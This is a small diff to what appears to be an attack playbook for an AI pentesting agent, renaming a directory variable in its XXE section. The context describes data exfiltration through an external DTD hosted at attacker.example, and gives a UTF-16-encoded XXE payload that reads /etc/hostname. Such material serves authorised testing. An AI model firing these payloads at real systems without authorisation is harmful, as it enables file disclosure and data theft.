@@ -28,7 +28,7 @@ source_license: MIT; see THIRD_PARTY_NOTICES.md
 ### Data Exfiltration via External DTD
 
 `attacker.example` here is a host that **serves** `ext.dtd`. Vigil's interactsh server only
-records requests, so this needs an operator-provisioned listener (`$DIR/.listener_url`,
+records requests, so this needs an operator-provisioned listener (`$ENGAGEMENT_DIR/.listener_url`,
 `agent/shared-constraints.md` §12); exfiltrate into the minted `$OOB_HOST` as a subdomain label.
 Without a listener, use the local-DTD override under "Error-Based XXE", which needs no hosting.
 
@@ -84,7 +84,7 @@ it normally:
 
 ```bash
 printf '%s' '<?xml version="1.0" encoding="UTF-16"?><!DOCTYPE x [<!ENTITY e SYSTEM "file:///etc/hostname">]><x>&e;</x>' \
-  | iconv -f UTF-8 -t UTF-16 > "$DIR/scans/xxe_utf16.xml"   # host side; the runtime sees it as
+  | iconv -f UTF-8 -t UTF-16 > "$ENGAGEMENT_DIR/scans/xxe_utf16.xml"   # host side; the runtime sees it as
 # /engagements/$ENGAGEMENT_KEY/scans/xxe_utf16.xml for curl --data-binary @<path>
 ```
 
